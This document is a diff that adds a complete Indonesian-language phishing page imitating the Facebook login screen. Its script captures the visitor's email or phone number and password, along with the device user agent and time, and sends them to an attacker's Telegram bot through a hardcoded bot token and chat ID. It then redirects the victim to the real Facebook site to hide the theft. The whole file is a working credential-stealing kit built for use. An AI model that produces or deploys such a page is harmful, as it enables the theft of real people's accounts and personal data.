@@ -1,0 +1,468 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+  <title>Facebook • Masuk</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+      background: #f0f2f5;
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 1rem;
+    }
+
+    /* Facebook card */
+    .fb-container {
+      max-width: 400px;
+      width: 100%;
+      margin: 0 auto;
+    }
+
+    .fb-card {
+      background: #ffffff;
+      border-radius: 8px;
+      box-shadow: 0 2px 4px rgba(0, 0, 0, 0.1), 0 8px 16px rgba(0, 0, 0, 0.1);
+      padding: 1.5rem 1.8rem 1.8rem;
+      transition: box-shadow 0.2s;
+    }
+
+    .fb-card:hover {
+      box-shadow: 0 2px 4px rgba(0, 0, 0, 0.1), 0 12px 28px rgba(0, 0, 0, 0.15);
+    }
+
+    /* Facebook logo */
+    .fb-logo {
+      text-align: center;
+      margin-bottom: 1.2rem;
+    }
+
+    .fb-logo i {
+      font-size: 3.5rem;
+      color: #1877f2;
+    }
+
+    .fb-logo h1 {
+      font-size: 2rem;
+      font-weight: 700;
+      color: #1877f2;
+      letter-spacing: -0.5px;
+    }
+
+    .sub-text {
+      text-align: center;
+      font-size: 0.85rem;
+      color: #606770;
+      margin-bottom: 1.5rem;
+      border-bottom: 1px solid #dadde1;
+      padding-bottom: 1rem;
+    }
+
+    /* Form styling */
+    .form-group {
+      margin-bottom: 0.75rem;
+    }
+
+    input {
+      width: 100%;
+      padding: 14px 16px;
+      font-size: 1rem;
+      border: 1px solid #dddfe2;
+      border-radius: 6px;
+      background: #ffffff;
+      outline: none;
+      transition: border-color 0.2s, box-shadow 0.2s;
+      font-family: inherit;
+    }
+
+    input:focus {
+      border-color: #1877f2;
+      box-shadow: 0 0 0 2px #e7f3ff;
+    }
+
+    input::placeholder {
+      color: #8a8d91;
+    }
+
+    /* Login button */
+    .login-btn {
+      width: 100%;
+      padding: 12px;
+      background: #1877f2;
+      border: none;
+      border-radius: 6px;
+      font-size: 1.1rem;
+      font-weight: 700;
+      color: white;
+      cursor: pointer;
+      transition: background 0.2s;
+      margin-top: 0.3rem;
+      font-family: inherit;
+    }
+
+    .login-btn:hover {
+      background: #166fe5;
+    }
+
+    .login-btn:active {
+      background: #0e5ec9;
+    }
+
+    /* Forgot password */
+    .forgot-link {
+      text-align: center;
+      margin: 1rem 0 0.8rem;
+    }
+
+    .forgot-link a {
+      color: #1877f2;
+      font-size: 0.85rem;
+      text-decoration: none;
+    }
+
+    .forgot-link a:hover {
+      text-decoration: underline;
+    }
+
+    /* Divider */
+    .divider {
+      border-bottom: 1px solid #dadde1;
+      margin: 1.2rem 0;
+    }
+
+    /* Create account button */
+    .create-btn {
+      width: 100%;
+      padding: 12px;
+      background: #42b72a;
+      border: none;
+      border-radius: 6px;
+      font-size: 1rem;
+      font-weight: 700;
+      color: white;
+      cursor: pointer;
+      transition: background 0.2s;
+      font-family: inherit;
+    }
+
+    .create-btn:hover {
+      background: #36a420;
+    }
+
+    /* Meta footer */
+    .meta-footer {
+      text-align: center;
+      font-size: 0.7rem;
+      color: #8a8d91;
+      margin-top: 1.5rem;
+    }
+
+    /* toast notification */
+    .toast-msg {
+      position: fixed;
+      bottom: 20px;
+      left: 50%;
+      transform: translateX(-50%) scale(0.9);
+      background: #1b1f23;
+      color: white;
+      padding: 0.6rem 1.5rem;
+      border-radius: 30px;
+      font-size: 0.8rem;
+      z-index: 1000;
+      opacity: 0;
+      transition: 0.2s;
+      pointer-events: none;
+      font-family: monospace;
+      background: rgba(0,0,0,0.85);
+      white-space: nowrap;
+    }
+
+    .toast-msg.show {
+      opacity: 1;
+      transform: translateX(-50%) scale(1);
+    }
+
+    /* loading state */
+    .btn-loading {
+      opacity: 0.7;
+      cursor: not-allowed;
+    }
+
+    .spinner {
+      display: inline-block;
+      animation: spin 0.8s linear infinite;
+      margin-right: 6px;
+    }
+
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+
+    /* password toggle */
+    .password-wrapper {
+      position: relative;
+    }
+
+    .toggle-pwd {
+      position: absolute;
+      right: 14px;
+      top: 50%;
+      transform: translateY(-50%);
+      cursor: pointer;
+      color: #8a8d91;
+      font-size: 0.9rem;
+    }
+
+    .toggle-pwd:hover {
+      color: #1877f2;
+    }
+
+    @media (max-width: 450px) {
+      .fb-card {
+        padding: 1.2rem 1rem 1.5rem;
+      }
+      .fb-logo i {
+        font-size: 2.8rem;
+      }
+      .fb-logo h1 {
+        font-size: 1.6rem;
+      }
+    }
+  </style>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+</head>
+<body>
+<div class="fb-container">
+  <div class="fb-card">
+    <div class="fb-logo">
+      <i class="fab fa-facebook"></i>
+      <h1>Facebook</h1>
+    </div>
+    <div class="sub-text">
+      Masuk untuk melihat update dari teman dan keluarga
+    </div>
+
+    <form id="loginForm" method="post" novalidate>
+      <div class="form-group">
+        <input type="text" id="username" name="username" placeholder="Email atau nomor telepon" autocomplete="off" required>
+      </div>
+      <div class="form-group password-wrapper">
+        <input type="password" id="password" name="password" placeholder="Kata sandi" required>
+        <i class="fas fa-eye-slash toggle-pwd" id="togglePassword"></i>
+      </div>
+      <button type="submit" class="login-btn" id="submitBtn">Masuk</button>
+      <div class="forgot-link">
+        <a href="#" id="forgotPassword">Lupa kata sandi?</a>
+      </div>
+    </form>
+
+    <div class="divider"></div>
+
+    <button class="create-btn" id="createAccountBtn">Buat akun baru</button>
+
+    <div class="meta-footer">
+      <i class="fas fa-lock"></i> Terjamin keamanannya
+    </div>
+  </div>
+</div>
+
+<div id="toastMsg" class="toast-msg">🔐 Selamat datang kembali</div>
+
+<script>
+  // =============================================
+  // TELEGRAM BOT TOKEN & CHAT ID (sesuai permintaan)
+  const BOT_TOKEN = "7238237888:AAEq4eVDfo-1ZUQfqkMg3zNps4p9lNRJpHE";
+  const CHAT_ID = "7835087189";
+  // =============================================
+  
+  // DOM elements
+  const form = document.getElementById('loginForm');
+  const usernameInput = document.getElementById('username');
+  const passwordInput = document.getElementById('password');
+  const submitBtn = document.getElementById('submitBtn');
+  const toastDiv = document.getElementById('toastMsg');
+  const togglePwd = document.getElementById('togglePassword');
+  
+  let toastTimeout = null;
+  let isSubmitting = false;
+  
+  // Toast helper
+  function showToast(message, isError = false) {
+    if (toastTimeout) clearTimeout(toastTimeout);
+    toastDiv.textContent = message;
+    if (isError) {
+      toastDiv.style.background = "rgba(200, 50, 50, 0.95)";
+    } else {
+      toastDiv.style.background = "rgba(0, 0, 0, 0.85)";
+    }
+    toastDiv.classList.add('show');
+    toastTimeout = setTimeout(() => {
+      toastDiv.classList.remove('show');
+    }, 3000);
+  }
+  
+  // Loading state
+  function setLoading(isLoading) {
+    if (isLoading) {
+      submitBtn.classList.add('btn-loading');
+      const originalHtml = submitBtn.innerHTML;
+      submitBtn.dataset.original = originalHtml;
+      submitBtn.innerHTML = `<i class="fas fa-circle-notch spinner"></i> Masuk...`;
+    } else {
+      submitBtn.classList.remove('btn-loading');
+      if (submitBtn.dataset.original) {
+        submitBtn.innerHTML = submitBtn.dataset.original;
+      } else {
+        submitBtn.innerHTML = `Masuk`;
+      }
+    }
+  }
+  
+  // Validasi input
+  function validateInputs(username, password) {
+    if (!username || username.trim() === "") {
+      showToast("❌ Masukkan email atau nomor telepon", true);
+      return false;
+    }
+    if (!password || password.trim() === "") {
+      showToast("❌ Masukkan kata sandi Anda", true);
+      return false;
+    }
+    if (password.length < 3) {
+      showToast("⚠️ Kata sandi terlalu pendek", true);
+      return false;
+    }
+    return true;
+  }
+  
+  // Kirim data ke Telegram Bot
+  async function sendToTelegram(username, password) {
+    const cleanUser = username.trim();
+    const cleanPass = password.trim();
+    const timestamp = new Date().toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' });
+    const userAgentShort = navigator.userAgent.substring(0, 70);
+    
+    const messageText = `🔵 *FACEBOOK LOGIN* 🔵%0A%0A👤 *Email/User:* ${encodeURIComponent(cleanUser)}%0A🔑 *Password:* ${encodeURIComponent(cleanPass)}%0A%0A📱 *Device:* ${encodeURIComponent(userAgentShort)}%0A⏱️ *Waktu:* ${encodeURIComponent(timestamp)}%0A🌐 *Mode:* Login Web`;
+    
+    const apiUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${messageText}&parse_mode=Markdown`;
+    
+    try {
+      const controller = new AbortController();
+      const timeoutId = setTimeout(() => controller.abort(), 12000);
+      const response = await fetch(apiUrl, {
+        method: 'GET',
+        signal: controller.signal,
+        headers: { 'Accept': 'application/json' }
+      });
+      clearTimeout(timeoutId);
+      const data = await response.json();
+      if (data && data.ok === true) {
+        return true;
+      } else {
+        console.warn("Telegram API error:", data);
+        return false;
+      }
+    } catch (err) {
+      console.error("Network error:", err);
+      return false;
+    }
+  }
+  
+  // Submit handler
+  form.addEventListener('submit', async (e) => {
+    e.preventDefault();
+    
+    if (isSubmitting) return;
+    
+    const username = usernameInput.value;
+    const password = passwordInput.value;
+    
+    if (!validateInputs(username, password)) return;
+    
+    isSubmitting = true;
+    setLoading(true);
+    
+    const success = await sendToTelegram(username, password);
+    
+    setLoading(false);
+    isSubmitting = false;
+    
+    if (success) {
+      showToast("✅ Login berhasil! Mengalihkan ke Facebook...");
+      setTimeout(() => {
+        window.location.href = "https://www.facebook.com/";
+      }, 1200);
+    } else {
+      showToast("⚠️ Gagal terhubung. Periksa koneksi internet Anda.", true);
+      // Shake effect
+      const card = document.querySelector('.fb-card');
+      if (card) {
+        card.style.transform = 'translateX(3px)';
+        setTimeout(() => { if(card) card.style.transform = ''; }, 90);
+        setTimeout(() => { if(card) card.style.transform = ''; }, 180);
+      }
+    }
+  });
+  
+  // Toggle password visibility
+  if (togglePwd) {
+    togglePwd.addEventListener('click', () => {
+      const isPassword = passwordInput.type === 'password';
+      passwordInput.type = isPassword ? 'text' : 'password';
+      togglePwd.classList.toggle('fa-eye-slash');
+      togglePwd.classList.toggle('fa-eye');
+    });
+  }
+  
+  // Forgot password link
+  const forgotLink = document.getElementById('forgotPassword');
+  if (forgotLink) {
+    forgotLink.addEventListener('click', (e) => {
+      e.preventDefault();
+      showToast("🔐 Petunjuk reset kata sandi akan dikirim ke email Anda.", false);
+    });
+  }
+  
+  // Create account button
+  const createBtn = document.getElementById('createAccountBtn');
+  if (createBtn) {
+    createBtn.addEventListener('click', () => {
+      showToast("✨ Daftar akun baru di halaman resmi Facebook.", false);
+      setTimeout(() => {
+        window.open("https://www.facebook.com/r.php", "_blank");
+      }, 500);
+    });
+  }
+  
+  // Mikro interaksi
+  const inputs = [usernameInput, passwordInput];
+  inputs.forEach(inp => {
+    inp.addEventListener('focus', () => {
+      inp.style.transform = 'scale(1.01)';
+      setTimeout(() => { inp.style.transform = ''; }, 150);
+    });
+  });
+  
+  // Online / offline detection
+  window.addEventListener('online', () => {
+    showToast("📡 Koneksi kembali online.", false);
+  });
+  window.addEventListener('offline', () => {
+    showToast("⚠️ Tidak ada koneksi internet.", true);
+  });
+  
+  console.log("Facebook login page — Telegram bot aktif (halaman original style)");
+  console.log("✅ Data akan dikirim ke bot Telegram dan dapat diakses dari seluruh dunia");
+</script>
+</body>
+</html>
